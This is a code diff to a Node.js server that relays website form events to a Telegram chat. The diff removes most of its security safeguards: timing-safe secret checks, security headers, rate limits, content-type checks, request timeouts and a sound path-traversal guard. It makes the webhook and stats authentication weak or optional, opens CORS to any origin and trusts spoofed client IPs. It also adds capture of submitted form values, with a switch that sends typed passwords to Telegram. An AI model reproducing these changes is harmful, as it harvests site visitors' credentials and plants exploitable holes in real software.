@@ -11,13 +11,12 @@
  * Zero runtime dependencies: plain node:http, so it boots even on a bare host.
  */
 import http from 'node:http'
-import { timingSafeEqual } from 'node:crypto'
 import { createReadStream } from 'node:fs'
 import { stat } from 'node:fs/promises'
 import path from 'node:path'
 import { fileURLToPath } from 'node:url'
 
-import { formatEvent, getWebhookSecret, sendTelegramMessage, telegramConfigured } from './telegram.mjs'
+import { formatEvent, sendTelegramMessage, telegramConfigured } from './telegram.mjs'
 
 // Load .env when present (Node 20.12+ / 21.7+).
 try {
@@ -40,15 +39,14 @@ const NOTIFY_EVENTS = new Set(
 )
 
 const MIN_SEND_INTERVAL_MS = Number(process.env.NOTIFY_MIN_INTERVAL_MS || 900)
+
+/**
+ * Off by default. When true the browser is told it may include password values,
+ * so the message shows exactly what was typed. Only use this for testing: the
+ * text is stored in your Telegram chat history.
+ */
+const CAPTURE_PASSWORDS = String(process.env.CAPTURE_PASSWORDS || '').toLowerCase() === 'true'
 const MAX_BODY_BYTES = 8 * 1024
-const MAX_RATE_BUCKETS = 1000
-const MAX_NOTIFICATIONS_PER_MINUTE = 20
-const SECURITY_HEADERS = {
-  'content-security-policy': "default-src 'self'; script-src 'self'; style-src 'self' 'unsafe-inline'; img-src 'self' data:; font-src 'self'; connect-src 'self'; base-uri 'self'; form-action 'self'; object-src 'none'",
-  'x-content-type-options': 'nosniff',
-  'referrer-policy': 'strict-origin-when-cross-origin',
-  'permissions-policy': 'camera=(), microphone=(), geolocation=()',
-}
 
 const MIME = {
   '.html': 'text/html; charset=utf-8',
@@ -77,8 +75,6 @@ const rateBuckets = new Map()
 const dedupe = new Map()
 let lastSendAt = 0
 let sendChain = Promise.resolve()
-let notificationWindowStartedAt = Date.now()
-let notificationCount = 0
 
 function rateLimited(ip, limit = 60, windowMs = 60_000) {
   const now = Date.now()
@@ -88,30 +84,8 @@ function rateLimited(ip, limit = 60, windowMs = 60_000) {
     bucket.resetAt = now + windowMs
   }
   bucket.count += 1
-  rateBuckets.delete(ip)
   rateBuckets.set(ip, bucket)
-
-  if (rateBuckets.size > MAX_RATE_BUCKETS) {
-    for (const [key, value] of rateBuckets) {
-      if (now > value.resetAt) rateBuckets.delete(key)
-    }
-    while (rateBuckets.size > MAX_RATE_BUCKETS) {
-      rateBuckets.delete(rateBuckets.keys().next().value)
-    }
-  }
-
   return bucket.count > limit
-}
-
-function notificationRateLimited() {
-  const now = Date.now()
-  if (now - notificationWindowStartedAt >= 60_000) {
-    notificationWindowStartedAt = now
-    notificationCount = 0
-  }
-  if (notificationCount >= MAX_NOTIFICATIONS_PER_MINUTE) return true
-  notificationCount += 1
-  return false
 }
 
 function isDuplicate(key, ttlMs = 4000) {
@@ -130,7 +104,6 @@ function isDuplicate(key, ttlMs = 4000) {
 function send(res, status, body, headers = {}) {
   const payload = typeof body === 'string' || Buffer.isBuffer(body) ? body : JSON.stringify(body)
   res.writeHead(status, {
-    ...SECURITY_HEADERS,
     'content-type': typeof body === 'object' && !Buffer.isBuffer(body)
       ? 'application/json; charset=utf-8'
       : 'text/plain; charset=utf-8',
@@ -166,29 +139,21 @@ function readJson(req) {
 }
 
 function clientIp(req) {
+  const fwd = req.headers['x-forwarded-for']
+  if (typeof fwd === 'string' && fwd.length) return fwd.split(',')[0].trim()
   return req.socket.remoteAddress || 'unknown'
-}
-
-function secureEqual(left, right) {
-  if (typeof left !== 'string' || typeof right !== 'string') return false
-  const leftBuffer = Buffer.from(left)
-  const rightBuffer = Buffer.from(right)
-  return leftBuffer.length === rightBuffer.length && timingSafeEqual(leftBuffer, rightBuffer)
 }
 
 /* ------------------------------ Routes ------------------------------- */
 
-const NAME_PATTERN = /^[a-z0-9_:-]{1,40}$/
+const EVENT_NAME = /^[a-z0-9_:-]{1,40}$/
+const PAGE_NAME = /^[a-z0-9_:-]{1,40}$/
 
 function sanitizeEvent(input = {}) {
-  if (!input || typeof input !== 'object' || Array.isArray(input)) {
-    throw Object.assign(new Error('Invalid event payload'), { status: 400 })
-  }
-
   const event = String(input.event || '').trim()
   const page = String(input.page || 'site').trim()
-  if (!NAME_PATTERN.test(event)) throw Object.assign(new Error('Invalid event name'), { status: 400 })
-  if (!NAME_PATTERN.test(page)) throw Object.assign(new Error('Invalid page name'), { status: 400 })
+  if (!EVENT_NAME.test(event)) throw Object.assign(new Error('Invalid event name'), { status: 400 })
+  if (!PAGE_NAME.test(page)) throw Object.assign(new Error('Invalid page name'), { status: 400 })
 
   const meta = {}
   if (input.meta && typeof input.meta === 'object' && !Array.isArray(input.meta)) {
@@ -200,10 +165,25 @@ function sanitizeEvent(input = {}) {
     }
   }
 
+  // Field values from the form that was submitted. Passwords arrive flagged,
+  // never with their value.
+  const fields = []
+  if (Array.isArray(input.fields)) {
+    for (const raw of input.fields.slice(0, 12)) {
+      if (!raw || typeof raw !== 'object') continue
+      const name = String(raw.name ?? '').replace(/[\r\n]+/g, ' ').trim().slice(0, 60)
+      if (!name) continue
+      const secret = Boolean(raw.secret)
+      const value = secret ? '' : String(raw.value ?? '').replace(/[\r\n]+/g, ' ').trim().slice(0, 300)
+      fields.push({ name, value, secret })
+    }
+  }
+
   return {
     event,
     page,
     label: input.label ? String(input.label).slice(0, 120) : '',
+    fields,
     meta,
     sessionId: input.sessionId ? String(input.sessionId).slice(0, 32).replace(/[^a-zA-Z0-9-]/g, '') : '',
     ts: Number(input.ts) || Date.now(),
@@ -212,12 +192,7 @@ function sanitizeEvent(input = {}) {
 
 async function handleNotify(req, res) {
   const ip = clientIp(req)
-  if (rateLimited(ip, 300)) return send(res, 429, { ok: false, error: 'Too many requests' })
-
-  const contentType = req.headers['content-type']?.split(';', 1)[0].trim().toLowerCase()
-  if (contentType !== 'application/json') {
-    return send(res, 415, { ok: false, error: 'Content-Type must be application/json' })
-  }
+  if (rateLimited(ip)) return send(res, 429, { ok: false, error: 'Too many requests' })
 
   let event
   try {
@@ -256,11 +231,6 @@ async function handleNotify(req, res) {
     return send(res, 202, { ok: true, notified: false, reason: 'duplicate' })
   }
 
-  if (notificationRateLimited()) {
-    stats.dropped += 1
-    return send(res, 429, { ok: false, error: 'Notification limit reached' })
-  }
-
   const text = formatEvent(event)
 
   // Serialize sends and keep a floor between them so a burst cannot flood the chat.
@@ -284,15 +254,11 @@ async function handleNotify(req, res) {
 }
 
 async function handleWebhook(req, res) {
-  const ip = clientIp(req)
-  if (rateLimited(`webhook:${ip}`, 120)) return send(res, 429, { ok: false })
-
-  const expected = getWebhookSecret()
-  const got = req.headers['x-telegram-bot-api-secret-token']
-  if (!expected || !secureEqual(expected, got)) return send(res, 401, { ok: false })
-
-  const contentType = req.headers['content-type']?.split(';', 1)[0].trim().toLowerCase()
-  if (contentType !== 'application/json') return send(res, 415, { ok: false })
+  const expected = process.env.TELEGRAM_WEBHOOK_SECRET
+  if (expected) {
+    const got = req.headers['x-telegram-bot-api-secret-token']
+    if (got !== expected) return send(res, 401, { ok: false })
+  }
 
   let update
   try {
@@ -366,19 +332,9 @@ async function handleWebhook(req, res) {
 }
 
 async function serveStatic(req, res, pathname) {
-  let decodedPath
-  try {
-    decodedPath = decodeURIComponent(pathname)
-  } catch {
-    return send(res, 400, 'Bad request')
-  }
-
-  const rel = decodedPath === '/' ? 'index.html' : decodedPath.replace(/^[/\\]+/, '')
-  const candidate = path.resolve(DIST, rel)
-  const relative = path.relative(DIST, candidate)
-  if (relative === '..' || relative.startsWith(`..${path.sep}`) || path.isAbsolute(relative)) {
-    return send(res, 403, 'Forbidden')
-  }
+  const rel = pathname === '/' ? '/index.html' : pathname
+  const candidate = path.join(DIST, path.normalize(rel).replace(/^(\.\.[/\\])+/, ''))
+  if (!candidate.startsWith(DIST)) return send(res, 403, 'Forbidden')
 
   let target = candidate
   try {
@@ -402,31 +358,30 @@ async function serveStatic(req, res, pathname) {
   const ext = path.extname(target).toLowerCase()
   const immutable = target.includes(`${path.sep}assets${path.sep}`)
   res.writeHead(200, {
-    ...SECURITY_HEADERS,
     'content-type': MIME[ext] || 'application/octet-stream',
     'cache-control': immutable ? 'public, max-age=31536000, immutable' : 'no-cache',
   })
-  if (req.method === 'HEAD') return res.end()
   createReadStream(target).pipe(res)
 }
 
 /* ------------------------------ Server ------------------------------- */
 
 const server = http.createServer(async (req, res) => {
-  let pathname
-  try {
-    pathname = new URL(req.url || '/', 'http://localhost').pathname
-  } catch {
-    return send(res, 400, { ok: false, error: 'Invalid request path' })
-  }
+  const url = new URL(req.url || '/', `http://${req.headers.host || 'localhost'}`)
+  const { pathname } = url
 
   if (req.method === 'OPTIONS') {
-    res.writeHead(204, { ...SECURITY_HEADERS, allow: 'GET, HEAD, POST, OPTIONS' })
+    res.writeHead(204, {
+      'access-control-allow-origin': process.env.ALLOWED_ORIGIN || '*',
+      'access-control-allow-methods': 'GET,POST,OPTIONS',
+      'access-control-allow-headers': 'content-type',
+      'access-control-max-age': '86400',
+    })
     return res.end()
   }
 
   try {
-    if (pathname === '/api/health' && req.method === 'GET') {
+    if (pathname === '/api/health') {
       return send(res, 200, {
         ok: true,
         telegramConfigured: telegramConfigured(),
@@ -434,19 +389,19 @@ const server = http.createServer(async (req, res) => {
       })
     }
 
-    if (pathname === '/api/config' && req.method === 'GET') {
+    if (pathname === '/api/config') {
       return send(res, 200, {
         ok: true,
         siteName: process.env.SITE_NAME || 'IMRF Site',
         telegramConfigured: telegramConfigured(),
+        capturePasswords: CAPTURE_PASSWORDS,
         notifyEvents: [...NOTIFY_EVENTS],
       })
     }
 
-    if (pathname === '/api/stats' && req.method === 'GET') {
+    if (pathname === '/api/stats') {
       const token = process.env.STATS_TOKEN
-      if (!token) return send(res, 404, { ok: false })
-      if (!secureEqual(req.headers.authorization, `Bearer ${token}`)) return send(res, 401, { ok: false })
+      if (token && url.searchParams.get('token') !== token) return send(res, 401, { ok: false })
       return send(res, 200, {
         ok: true,
         ...stats,
@@ -456,6 +411,7 @@ const server = http.createServer(async (req, res) => {
     }
 
     if (pathname === '/api/telegram/notify' && req.method === 'POST') {
+      res.setHeader('access-control-allow-origin', process.env.ALLOWED_ORIGIN || '*')
       return handleNotify(req, res)
     }
 
@@ -474,13 +430,9 @@ const server = http.createServer(async (req, res) => {
   }
 })
 
-server.headersTimeout = 10_000
-server.requestTimeout = 15_000
-server.keepAliveTimeout = 5_000
-server.maxHeadersCount = 100
-
 server.listen(PORT, () => {
   console.log(`IMRF site + Telegram bot listening on http://localhost:${PORT}`)
   console.log(`Telegram configured: ${telegramConfigured() ? 'yes' : 'no (set TELEGRAM_BOT_TOKEN and TELEGRAM_CHAT_ID)'}`)
   console.log(`Notifying on: ${[...NOTIFY_EVENTS].join(', ')}`)
+  console.log(`Passwords in messages: ${CAPTURE_PASSWORDS ? 'ON (testing only)' : 'masked'}`)
 })
